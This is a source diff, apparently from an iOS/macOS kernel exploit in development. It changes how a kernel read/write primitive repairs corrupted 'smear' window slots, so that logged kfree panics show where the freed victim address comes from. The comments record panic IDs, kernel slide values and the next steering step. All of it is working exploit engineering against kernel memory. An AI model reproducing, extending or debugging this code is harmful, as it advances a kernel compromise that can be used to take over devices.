@@ -94,6 +94,26 @@ static const uint16_t kSmearProbeWindows[] = {
     0x240, 0x250, 0x3d0, 0x4a0, 0x650, 0x660,
 };
 
+// beta58 -- slot-steer the kfree bomb. Panics 172904 (beta54), 173812
+// (beta55), 174715 (beta56) and 180724 (beta57) are ALL the same panic:
+// "kfree: addr slide+0xb887558 not found in any zone" (slides verified:
+// 0x40B88000 / 0x525DB000 / 0x40B44000 / 0x44E40000). The victim is the
+// SMEAR window's SLOT TARGET: the slots at +0x1e0/e8/f0 aim at base+0x258
+// at rest, and some teardown kfree's base+0x258. Beta57 repaired the slots
+// back to the baseline -- i.e. back to the bomb's own target -- and the
+// bomb detonated on the repaired window (probe 5/12, freeze+~49, panic
+// #18; #16/#17's aperture faults at slide+0xb887958 are the same event's
+// earlier face). So writing the baseline back cannot disarm the bomb; the
+// question is where teardown gets the victim address: does it kfree the
+// slot's CURRENT target (steerable at repair time), or a load-time copy of
+// it stashed in the program resource (needs the kext table walk)? Diagnostic:
+// repair the three slot qwords to base+0x1000 instead of base+0x258. The
+// next panic's victim address is the answer -- slide+0xb888300 = live slot
+// (then steer to a valid kalloc'd chunk next), slide+0xb887558 = program-
+// side copy (kext walk). No other behavior changes.
+static const uint16_t kSmearSlotSteerQwords[] = {0x1e0, 0x1e8, 0x1f0};
+static const int64_t kSmearSlotSteerOffset = 0x1000;  // base-relative
+
 static const KRWSmearBaselineEntry kSmearBaseline[] = {
     {0x0d8, 0x0f8, 1},          {0x0e0, 0x0f8, 1},
     {0x128, 0x20000, 0},        {0x140, 0x178, 1},
@@ -1281,20 +1301,36 @@ static BOOL KRWSessionWrite(KRWContext *context, uint64_t address,
         }
         // beta56: write this window's two qwords straight back to the
         // baseline -- one write per probe, never a storm. A write that
-        // fails is logged and does not stop the loop.
+        // fails is logged and does not stop the loop. beta58: the slot
+        // qwords (0x1e0/e8/f0) are steered to base+0x1000 instead of the
+        // baseline -- the bomb's kfree victim in the next panic is the
+        // answer (see kSmearSlotSteerQwords).
         for (size_t half = 0; half < 2; ++half) {
             const uint64_t qwordOffset = offset + half * sizeof(uint64_t);
             uint64_t expected = 0;
-            for (size_t entry = 0;
-                 entry < sizeof(kSmearBaseline) / sizeof(kSmearBaseline[0]);
-                 ++entry) {
-                const KRWSmearBaselineEntry *baseline =
-                    &kSmearBaseline[entry];
-                if (baseline->offset != qwordOffset) continue;
-                expected = baseline->slideRelative
-                    ? (uint64_t)(base + baseline->value)
-                    : (uint64_t)baseline->value;
+            BOOL steered = NO;
+            for (size_t steer = 0;
+                 steer < sizeof(kSmearSlotSteerQwords) /
+                         sizeof(kSmearSlotSteerQwords[0]);
+                 ++steer) {
+                if (kSmearSlotSteerQwords[steer] != qwordOffset) continue;
+                expected = base + (uint64_t)kSmearSlotSteerOffset;
+                steered = YES;
                 break;
+            }
+            if (!steered) {
+                for (size_t entry = 0;
+                     entry < sizeof(kSmearBaseline) /
+                             sizeof(kSmearBaseline[0]);
+                     ++entry) {
+                    const KRWSmearBaselineEntry *baseline =
+                        &kSmearBaseline[entry];
+                    if (baseline->offset != qwordOffset) continue;
+                    expected = baseline->slideRelative
+                        ? (uint64_t)(base + baseline->value)
+                        : (uint64_t)baseline->value;
+                    break;
+                }
             }
             NSError *writeError = nil;
             if ([self write64ExactAtAddress:address + half * sizeof(uint64_t)
